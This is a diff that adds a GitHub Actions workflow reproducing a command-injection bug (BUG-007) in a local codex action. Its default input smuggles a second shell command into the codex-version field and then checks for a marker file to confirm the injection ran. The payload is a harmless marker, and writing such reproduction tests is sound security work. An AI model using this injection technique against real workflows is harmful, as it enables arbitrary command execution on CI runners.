@@ -1,0 +1,43 @@
+name: BUG-007 PoC
+
+on:
+  workflow_dispatch:
+    inputs:
+      codex_version:
+        description: Payload for the vulnerable codex-version input
+        required: true
+        type: string
+        default: 'latest"; echo INJECTED_BUG007; touch /tmp/bug007_marker; #'
+
+jobs:
+  verify:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+    steps:
+      - name: Checkout repository
+        uses: actions/checkout@v5
+
+      - name: Clear previous marker
+        shell: bash
+        run: rm -f /tmp/bug007_marker
+
+      - name: Run vulnerable local codex-action
+        id: run_poc
+        continue-on-error: true
+        uses: ./
+        with:
+          codex-version: ${{ github.event.inputs.codex_version }}
+
+      - name: Confirm injected command ran
+        shell: bash
+        run: |
+          if [[ ! -f /tmp/bug007_marker ]]; then
+            echo "BUG-007 marker not found; injection did not reproduce." >&2
+            echo "Action step outcome: ${{ steps.run_poc.outcome }}" >&2
+            exit 1
+          fi
+
+          echo "BUG-007 reproduced."
+          echo "Action step outcome: ${{ steps.run_poc.outcome }}"
+          echo "Marker file created by injected shell command: /tmp/bug007_marker"
